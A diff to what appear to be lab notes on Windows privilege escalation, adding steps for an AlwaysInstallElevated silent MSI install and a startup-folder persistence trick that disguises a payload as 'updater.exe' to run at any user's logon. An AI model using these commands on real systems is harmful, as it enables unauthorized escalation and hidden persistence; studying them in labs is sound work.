@@ -99,6 +99,8 @@ exploit -j
 ```
 You will need one instance per exploit port, for instance if I had one using port 4444 and another using port 5555, I would have two shells open, one for each port
 
+Most exploits are quite simple after you have the malicious files on the machine, It's just a matter of placing them in the correct directory, maybe running some powershell, and triggering it.
+
 [Exploit 1: AlwaysInstallElevated](https://drive.google.com/file/d/18UscHYygTX2nyH2fixjIYTRiBQKbd2FY/view?usp=drive_link)
 
 Trigger the msi installer:
@@ -107,10 +109,17 @@ Trigger the msi installer:
 Start-Process -FilePath "msiexec.exe" -ArgumentList "/quiet /qn /i C:\Users\champuser\downloads\payload_installer.msi" -NoNewWindow -Wait
 ```
 
-Exploit 2: 
+[Exploit 2: Startup Folder](url)
 
-IN PROGRESS
+After verifying write access in the startup folder any way you wish, move the file to the directory.
 
+```
+# copy to startup folder dir
+copy "C:\Users\champuser\downloads\Program.exe" `
+"$env:ProgramData\Microsoft\Windows\Start Menu\Programs\Startup\updater.exe
+```
+
+Then, Wait for the trigger. The payload will execute next time any user logs in.
 
 [Exploit 3: Missing Service Binary](https://drive.google.com/file/d/1q1h3U3DywtoC6TWsowsRvztOnR4owvl6/view?usp=drive_link)
 
